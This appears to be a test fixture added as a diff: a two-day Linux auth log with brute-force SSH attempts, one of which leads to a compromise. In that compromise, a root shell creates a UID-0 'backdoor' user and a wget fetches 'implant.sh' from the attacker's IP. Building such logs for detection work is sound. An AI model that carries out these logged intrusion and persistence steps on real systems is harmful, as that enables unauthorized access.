@@ -1,0 +1,118 @@
+Mar 28 00:01:14 webserver sshd[1842]: Server listening on 0.0.0.0 port 22.
+Mar 28 00:01:14 webserver sshd[1842]: Server listening on :: port 22.
+Mar 28 06:12:03 webserver sshd[2341]: Accepted publickey for deploy from 10.0.1.15 port 51234 ssh2
+Mar 28 06:12:04 webserver systemd-logind[891]: New session 12 of user deploy.
+Mar 28 08:30:11 webserver sudo:    deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Mar 28 08:30:11 webserver sudo: pam_unix(sudo:session): session opened for user root by deploy(uid=1001)
+Mar 28 08:30:12 webserver sudo: pam_unix(sudo:session): session closed for user root
+Mar 28 09:45:22 webserver sshd[2891]: Accepted publickey for alice from 192.168.1.44 port 49201 ssh2
+Mar 28 09:45:22 webserver systemd-logind[891]: New session 13 of user alice.
+Mar 28 10:02:05 webserver sudo:    alice : TTY=pts/1 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/apt update
+Mar 28 11:30:00 webserver sshd[3201]: Disconnected from user alice 192.168.1.44 port 49201
+Mar 28 14:22:17 webserver sshd[3891]: Invalid user admin from 185.220.101.47 port 36412
+Mar 28 14:22:17 webserver sshd[3891]: pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=185.220.101.47
+Mar 28 14:22:17 webserver sshd[3891]: Failed password for invalid user admin from 185.220.101.47 port 36412 ssh2
+Mar 28 14:22:19 webserver sshd[3892]: Invalid user root from 185.220.101.47 port 36413
+Mar 28 14:22:19 webserver sshd[3892]: Failed password for invalid user root from 185.220.101.47 port 36413 ssh2
+Mar 28 14:22:21 webserver sshd[3893]: Invalid user ubuntu from 185.220.101.47 port 36414
+Mar 28 14:22:21 webserver sshd[3893]: Failed password for invalid user ubuntu from 185.220.101.47 port 36414 ssh2
+Mar 28 14:22:23 webserver sshd[3894]: Invalid user test from 185.220.101.47 port 36415
+Mar 28 14:22:23 webserver sshd[3894]: Failed password for invalid user test from 185.220.101.47 port 36415 ssh2
+Mar 28 14:22:25 webserver sshd[3895]: Failed password for root from 185.220.101.47 port 36416 ssh2
+Mar 28 14:22:27 webserver sshd[3896]: Failed password for root from 185.220.101.47 port 36417 ssh2
+Mar 28 14:22:29 webserver sshd[3897]: Invalid user git from 185.220.101.47 port 36418
+Mar 28 14:22:29 webserver sshd[3897]: Failed password for invalid user git from 185.220.101.47 port 36418 ssh2
+Mar 28 14:22:31 webserver sshd[3898]: Invalid user oracle from 185.220.101.47 port 36419
+Mar 28 14:22:31 webserver sshd[3898]: Failed password for invalid user oracle from 185.220.101.47 port 36419 ssh2
+Mar 28 14:22:33 webserver sshd[3899]: Invalid user ftpuser from 185.220.101.47 port 36420
+Mar 28 14:22:33 webserver sshd[3899]: Failed password for invalid user ftpuser from 185.220.101.47 port 36420 ssh2
+Mar 28 14:22:35 webserver sshd[3900]: Invalid user postgres from 185.220.101.47 port 36421
+Mar 28 14:22:35 webserver sshd[3900]: Failed password for invalid user postgres from 185.220.101.47 port 36421 ssh2
+Mar 28 14:22:37 webserver sshd[3901]: Failed password for root from 185.220.101.47 port 36422 ssh2
+Mar 28 14:22:39 webserver sshd[3902]: Invalid user pi from 185.220.101.47 port 36423
+Mar 28 14:22:39 webserver sshd[3902]: Failed password for invalid user pi from 185.220.101.47 port 36423 ssh2
+Mar 28 14:22:41 webserver sshd[3903]: Failed password for root from 185.220.101.47 port 36424 ssh2
+Mar 28 14:22:43 webserver sshd[3904]: Invalid user deploy from 185.220.101.47 port 36425
+Mar 28 14:22:43 webserver sshd[3904]: Failed password for invalid user deploy from 185.220.101.47 port 36425 ssh2
+Mar 28 14:22:45 webserver sshd[3905]: Invalid user user from 185.220.101.47 port 36426
+Mar 28 14:22:45 webserver sshd[3905]: Failed password for invalid user user from 185.220.101.47 port 36426 ssh2
+Mar 28 14:22:47 webserver sshd[3906]: Invalid user backup from 185.220.101.47 port 36427
+Mar 28 14:22:47 webserver sshd[3906]: Failed password for invalid user backup from 185.220.101.47 port 36427 ssh2
+Mar 28 14:22:49 webserver sshd[3907]: Failed password for root from 185.220.101.47 port 36428 ssh2
+Mar 28 14:22:51 webserver sshd[3908]: Invalid user www-data from 185.220.101.47 port 36429
+Mar 28 14:22:51 webserver sshd[3908]: Failed password for invalid user www-data from 185.220.101.47 port 36429 ssh2
+Mar 28 14:22:53 webserver sshd[3909]: Failed password for root from 185.220.101.47 port 36430 ssh2
+Mar 28 14:22:55 webserver sshd[3910]: Invalid user mysql from 185.220.101.47 port 36431
+Mar 28 14:22:55 webserver sshd[3910]: Failed password for invalid user mysql from 185.220.101.47 port 36431 ssh2
+Mar 28 14:22:57 webserver sshd[3911]: Invalid user jenkins from 185.220.101.47 port 36432
+Mar 28 14:22:57 webserver sshd[3911]: Failed password for invalid user jenkins from 185.220.101.47 port 36432 ssh2
+Mar 28 14:22:59 webserver sshd[3912]: Invalid user hadoop from 185.220.101.47 port 36433
+Mar 28 14:22:59 webserver sshd[3912]: Failed password for invalid user hadoop from 185.220.101.47 port 36433 ssh2
+Mar 28 14:23:01 webserver sshd[3913]: Invalid user admin from 185.220.101.47 port 36434
+Mar 28 14:23:01 webserver sshd[3913]: Failed password for invalid user admin from 185.220.101.47 port 36434 ssh2
+Mar 28 14:23:03 webserver sshd[3914]: Invalid user ubuntu from 185.220.101.47 port 36435
+Mar 28 14:23:03 webserver sshd[3914]: Failed password for invalid user ubuntu from 185.220.101.47 port 36435 ssh2
+Mar 28 14:23:05 webserver sshd[3915]: Failed password for root from 185.220.101.47 port 36436 ssh2
+Mar 28 14:23:07 webserver sshd[3916]: Invalid user tomcat from 185.220.101.47 port 36437
+Mar 28 14:23:07 webserver sshd[3916]: Failed password for invalid user tomcat from 185.220.101.47 port 36437 ssh2
+Mar 28 14:23:09 webserver sshd[3917]: Invalid user ansible from 185.220.101.47 port 36438
+Mar 28 14:23:09 webserver sshd[3917]: Failed password for invalid user ansible from 185.220.101.47 port 36438 ssh2
+Mar 28 14:23:11 webserver sshd[3918]: Invalid user ec2-user from 185.220.101.47 port 36439
+Mar 28 14:23:11 webserver sshd[3918]: Failed password for invalid user ec2-user from 185.220.101.47 port 36439 ssh2
+Mar 28 14:23:13 webserver sshd[3919]: Failed password for root from 185.220.101.47 port 36440 ssh2
+Mar 28 14:23:15 webserver sshd[3920]: Invalid user vagrant from 185.220.101.47 port 36441
+Mar 28 14:23:15 webserver sshd[3920]: Failed password for invalid user vagrant from 185.220.101.47 port 36441 ssh2
+Mar 28 14:23:17 webserver sshd[3921]: Invalid user centos from 185.220.101.47 port 36442
+Mar 28 14:23:17 webserver sshd[3921]: Failed password for invalid user centos from 185.220.101.47 port 36442 ssh2
+Mar 28 14:23:19 webserver sshd[3922]: Failed password for root from 185.220.101.47 port 36443 ssh2
+Mar 28 14:23:21 webserver sshd[3923]: Invalid user service from 185.220.101.47 port 36444
+Mar 28 14:23:21 webserver sshd[3923]: Failed password for invalid user service from 185.220.101.47 port 36444 ssh2
+Mar 28 14:23:23 webserver sshd[3924]: Invalid user deploy from 185.220.101.47 port 36445
+Mar 28 14:23:23 webserver sshd[3924]: Failed password for invalid user deploy from 185.220.101.47 port 36445 ssh2
+Mar 28 14:23:25 webserver sshd[3925]: Failed password for root from 185.220.101.47 port 36446 ssh2
+Mar 28 14:23:27 webserver sshd[3926]: Invalid user ftpuser from 185.220.101.47 port 36447
+Mar 28 14:23:27 webserver sshd[3926]: Failed password for invalid user ftpuser from 185.220.101.47 port 36447 ssh2
+Mar 28 14:23:35 webserver sshd[3927]: Accepted password for deploy from 185.220.101.47 port 36448 ssh2
+Mar 28 14:23:35 webserver systemd-logind[891]: New session 21 of user deploy.
+Mar 28 14:23:47 webserver sudo:   deploy : TTY=pts/2 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/bash
+Mar 28 14:23:47 webserver sudo: pam_unix(sudo:session): session opened for user root by deploy(uid=1001)
+Mar 28 14:24:02 webserver useradd[4012]: new user: name=backdoor, UID=0, GID=0, home=/root, shell=/bin/bash
+Mar 28 14:24:08 webserver sudo:     root : TTY=pts/2 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/wget http://185.220.101.47/implant.sh
+Mar 28 14:24:15 webserver su[4055]: Successful su for backdoor by root
+Mar 28 14:24:15 webserver su[4055]: + pts/2 root:backdoor
+Mar 28 14:25:00 webserver sshd[4103]: Accepted publickey for backdoor from 185.220.101.47 port 36512 ssh2
+Mar 28 14:25:00 webserver systemd-logind[891]: New session 22 of user backdoor.
+Mar 28 15:00:14 webserver sshd[4411]: Failed password for bob from 203.0.113.88 port 52100 ssh2
+Mar 28 15:00:16 webserver sshd[4412]: Failed password for bob from 203.0.113.88 port 52101 ssh2
+Mar 28 15:00:18 webserver sshd[4413]: Failed password for bob from 203.0.113.88 port 52102 ssh2
+Mar 28 15:00:20 webserver sshd[4414]: Accepted password for bob from 203.0.113.88 port 52103 ssh2
+Mar 28 15:00:20 webserver systemd-logind[891]: New session 23 of user bob.
+Mar 28 16:30:00 webserver sshd[4891]: Accepted publickey for deploy from 10.0.1.15 port 52001 ssh2
+Mar 28 16:30:00 webserver systemd-logind[891]: New session 24 of user deploy.
+Mar 28 17:00:00 webserver sshd[5001]: Connection closed by 185.220.101.47 port 36512 [preauth]
+Mar 28 22:15:33 webserver sshd[5512]: Failed password for root from 198.199.112.41 port 44100 ssh2
+Mar 28 22:15:35 webserver sshd[5513]: Failed password for root from 198.199.112.41 port 44101 ssh2
+Mar 28 22:15:37 webserver sshd[5514]: Invalid user guest from 198.199.112.41 port 44102
+Mar 28 22:15:37 webserver sshd[5514]: Failed password for invalid user guest from 198.199.112.41 port 44102 ssh2
+Mar 28 22:15:39 webserver sshd[5515]: Failed password for root from 198.199.112.41 port 44103 ssh2
+Mar 28 22:15:41 webserver sshd[5516]: Invalid user admin from 198.199.112.41 port 44104
+Mar 28 22:15:41 webserver sshd[5516]: Failed password for invalid user admin from 198.199.112.41 port 44104 ssh2
+Mar 29 03:42:11 webserver sshd[6121]: Accepted publickey for alice from 203.0.113.99 port 61230 ssh2
+Mar 29 03:42:11 webserver systemd-logind[891]: New session 30 of user alice.
+Mar 29 03:42:45 webserver sudo:    alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/sbin/shutdown -r now
+Mar 29 08:01:02 webserver sshd[7001]: Server listening on 0.0.0.0 port 22.
+Mar 29 08:05:44 webserver sshd[7122]: Accepted publickey for deploy from 10.0.1.15 port 53100 ssh2
+Mar 29 09:10:00 webserver userdel[7412]: delete user 'testaccount'
+Mar 29 10:22:17 webserver sshd[7891]: Failed password for root from 45.142.212.100 port 41000 ssh2
+Mar 29 10:22:18 webserver sshd[7892]: Failed password for root from 45.142.212.100 port 41001 ssh2
+Mar 29 10:22:19 webserver sshd[7893]: Failed password for root from 45.142.212.100 port 41002 ssh2
+Mar 29 10:22:20 webserver sshd[7894]: Failed password for root from 45.142.212.100 port 41003 ssh2
+Mar 29 10:22:21 webserver sshd[7895]: Failed password for root from 45.142.212.100 port 41004 ssh2
+Mar 29 10:22:22 webserver sshd[7896]: Failed password for root from 45.142.212.100 port 41005 ssh2
+Mar 29 10:22:23 webserver sshd[7897]: Failed password for root from 45.142.212.100 port 41006 ssh2
+Mar 29 10:22:24 webserver sshd[7898]: Failed password for root from 45.142.212.100 port 41007 ssh2
+Mar 29 10:22:25 webserver sshd[7899]: Failed password for root from 45.142.212.100 port 41008 ssh2
+Mar 29 10:22:26 webserver sshd[7900]: Failed password for root from 45.142.212.100 port 41009 ssh2
+Mar 29 15:30:00 webserver sshd[8501]: Accepted publickey for alice from 192.168.1.44 port 50100 ssh2
+Mar 29 15:30:00 webserver systemd-logind[891]: New session 40 of user alice.
+Mar 29 15:30:12 webserver sudo:    alice : TTY=pts/1 ; PWD=/var/www ; USER=www-data ; COMMAND=/usr/bin/php artisan migrate
